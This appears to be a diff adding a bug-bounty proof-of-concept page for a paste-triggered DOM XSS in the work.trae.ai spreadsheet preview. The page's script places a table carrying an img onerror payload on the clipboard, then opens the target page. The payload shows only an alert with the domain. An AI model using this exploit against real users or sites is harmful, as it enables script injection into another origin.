@@ -1,0 +1,23 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>PoC: paste DOM XSS, work.trae.ai/preview/file</title>
+<body style="font:16px sans-serif;max-width:640px;margin:40px auto">
+<h1>PoC: paste DOM XSS in work.trae.ai/preview/file</h1>
+<p>Demonstration for a bug bounty report. The button copies a small table to the clipboard and opens the TRAE spreadsheet preview in this tab. Click a cell there and press Ctrl+V. The script in the copied HTML then runs in the work.trae.ai origin and shows an alert with document.domain.</p>
+<button id="go" style="font-size:20px;padding:12px 20px">Copy table and open it in TRAE</button>
+<p id="s"></p>
+<script>
+var html = '<table><tr><td>Name</td><td>Total<img src=x onerror="document.title=\'PASTEPWN \'+document.domain;alert(document.domain)"></td></tr></table>';
+var target = 'https://work.trae.ai/preview/file?type=csv&url=' + encodeURIComponent('data:text/csv,Name,Total%0AAlice,10%0ABob,20');
+document.getElementById('go').onclick = function () {
+  document.addEventListener('copy', function (e) {
+    e.clipboardData.setData('text/html', html);
+    e.clipboardData.setData('text/plain', 'Name\tTotal');
+    e.preventDefault();
+  }, { once: true });
+  document.getElementById('s').textContent = 'copied: ' + document.execCommand('copy');
+  location.href = target;
+};
+</script>
+</body>
